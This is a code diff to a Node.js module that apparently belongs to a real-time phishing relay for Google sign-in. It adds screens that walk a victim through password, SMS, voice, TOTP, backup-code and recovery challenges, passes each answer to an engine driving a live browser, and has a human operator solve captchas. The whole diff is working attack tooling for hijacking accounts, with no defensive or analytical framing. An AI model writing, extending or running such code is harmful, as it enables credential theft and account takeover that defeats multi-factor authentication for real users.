@@ -9,15 +9,38 @@ async function ensure(req) {
   return created.session_id;
 }
 
+/* Keep whatever Google printed so the next page can show it. */
+function remember(req, result) {
+  if (result.masked) req.session.masked = result.masked;
+  if (result.suffix) req.session.suffix = result.suffix;
+  if (Array.isArray(result.options)) req.session.options = result.options;
+}
+
 function screenFor(req, result, fallbackEmail) {
-  const email = fallbackEmail || '';
+  const email = fallbackEmail || req.session.email || '';
+
+  remember(req, result);
 
   switch (result.status) {
     case 'password_required':
       return { next: `/password?u=${encodeURIComponent(email)}` };
 
     case 'code_required':
+    case 'sms_code_required':
+    case 'voice_code_required':
       return { next: '/challenge?m=code' };
+
+    case 'totp_required':
+      return { next: '/challenge?m=totp' };
+
+    case 'backup_required':
+      return { next: '/challenge?m=backup' };
+
+    case 'recovery_email_required':
+      return { next: '/challenge?m=recovery_email' };
+
+    case 'recovery_phone_required':
+      return { next: '/challenge?m=recovery_phone' };
 
     case 'device_approval':
       return { next: '/challenge?m=device' };
@@ -29,6 +52,9 @@ function screenFor(req, result, fallbackEmail) {
     case 'home_address':
       return { next: '/challenge?m=skip' };
 
+    case 'captcha':
+      return { next: '/captcha' };
+
     case 'success':
       return { next: '/account', success: true };
 
@@ -36,19 +62,13 @@ function screenFor(req, result, fallbackEmail) {
       return { next: '/?e=nouser' };
 
     case 'wrong_password':
-      return { next: `/password?u=${encodeURIComponent(email)}&e=bad` };
+      return { next: `/password?u=${encodeURIComponent(email)}&e=password` };
 
-case 'blocked':
+    case 'blocked':
       return { next: '/blocked' };
 
-    case 'captcha':
-      return { next: '/captcha' };
-
-    case 'email_required':
-      return { next: '/' };
-
-default:
-      return { next: '/challenge?m=method' };
+    default:
+      return { next: '/challenge?m=unknown' };
   }
 }
 
@@ -69,17 +89,17 @@ async function submitCode(req, code) {
 
 async function submitTotp(req, code) {
   const sid = await ensure(req);
-  return apply(req, await engine.totp(sid, code));
+  return screenFor(req, await engine.totp(sid, code), req.session.email);
 }
 
 async function submitBackup(req, code) {
   const sid = await ensure(req);
-  return apply(req, await engine.backup(sid, code));
+  return screenFor(req, await engine.backup(sid, code), req.session.email);
 }
 
 async function submitRecovery(req, value) {
   const sid = await ensure(req);
-  return apply(req, await engine.recovery(sid, value));
+  return screenFor(req, await engine.recovery(sid, value), req.session.email);
 }
 
 async function submitChoice(req, payload) {
@@ -92,9 +112,28 @@ async function skip(req) {
   return screenFor(req, await engine.skip(sid), req.session.email);
 }
 
+/* The operator has solved the captcha in the live browser; re-read the page. */
+async function submitCaptcha(req) {
+  const sid = await ensure(req);
+  return screenFor(req, await engine.status(sid), req.session.email);
+}
+
 async function refresh(req) {
   const sid = await ensure(req);
   return screenFor(req, await engine.status(sid), req.session.email);
 }
 
-module.exports = { submitEmail, submitPassword, submitCode, submitChoice, submitTotp, submitBackup, submitRecovery, skip, refresh };
+module.exports = {
+  ensure,
+  screenFor,
+  submitEmail,
+  submitPassword,
+  submitCode,
+  submitTotp,
+  submitBackup,
+  submitRecovery,
+  submitChoice,
+  submitCaptcha,
+  skip,
+  refresh,
+};
